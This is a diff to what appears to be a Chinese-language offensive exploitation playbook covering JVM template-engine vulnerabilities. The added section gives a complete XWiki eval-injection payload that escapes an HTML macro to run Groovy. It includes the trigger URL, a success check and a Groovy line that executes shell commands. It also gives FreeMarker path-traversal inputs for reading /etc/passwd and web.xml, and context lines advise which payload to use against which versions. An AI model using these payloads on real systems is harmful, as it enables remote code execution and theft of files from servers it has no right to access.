@@ -417,3 +417,27 @@ curl -s -X POST 'http://target/api/render' -H 'Content-Type: application/json' -
 - **106446**（4.7.9）：4.7.9 只校验 `PathExpression` / `NumberLiteral` / `BooleanLiteral` 的 `value`，`Program.blockParams.length` 不在校验范围 → 老 payload 失效，新路径仍通
 
 打 4.7.9 用上面 blockParams 那条；打 ≤4.7.8 直接用 33937 原始 payload（更短、有现成 shell）。
+
+## JVM 模板引擎两连：XWiki Eval Injection + FreeMarker 路径穿越（2026-11）
+
+详见 `references/java-template-engines-2026-11.md`。
+
+**XWiki 渲染引擎 Eval Injection（CVSS 9.9，CVE-2025-53837，修 14.10.2 / 15.0-rc-1）** —— rendering 输出被当 HTML macro 的内容**不做转义**直接拼进去，用户可以闭合 HTML macro 再注入 script macro，以**编程权限**执行 Groovy/Python → RCE。门槛极低：任何能编辑自己用户 profile 的用户即可。
+
+构造一个 `XWiki.UIExtensionClass` 对象，内容为
+`{{html wiki="true"}}~{~{~/~h~t~m~l~}~}~ ~{~{~c~a~c~h~e~}~}~{~{~g~r~o~o~v~y~}~}p~r~i~n~t~l~n~(~1~)~{~{~/~g~r~o~o~v~y~}~}~{~{~/~c~a~c~h~e~}~}{{/html}}`，
+extension point id `org.xwiki.platform.html.head`，scope `current user`，然后访问
+
+`GET <xwiki>/xwiki/bin/view/Main/?sheet=CKEditor.ContentSheet&xpage=plain`
+
+判据：输出以 `{{/html}} {{cache}}{{groovy}}println(1){{/groovy}}{{/cache}}` 开头（未转义）；修复后是 ` 1</p>`。
+拿到 Groovy 后 `println("id".execute().text)` 即执行命令。
+
+**Apache FreeMarker 路径穿越（CVSS 9.1，CVE-2026-84939，2.2.0–2.3.34，修 2.3.35）** —— localized lookup（**默认开启**）用攻击者可控的 locale 标识符拼模板路径，不做归一化。
+
+`Accept-Language: ../../../../etc/passwd` / `?lang=..%2f..%2f..%2fWEB-INF%2fweb.xml`
+
+边界（官方明说）：`FileTemplateLoader` 仍会挡 `..` 逃出 baseDir；其他 `TemplateLoader` 实现不受此保护。所以能不能读文件取决于 loader 类型。
+判据：返回的语言版本变了，或错误栈里出现规范化后的外部路径。
+
+**数据口径**：maven 生态在 GHSA 里覆盖稀疏 —— 30 天 critical 只有 2 条且 `cvss=null`，60 天才 5 条有分值。查 Java 漏洞走 NVD + 厂商 Jira + OSV，别只盯 GHSA。
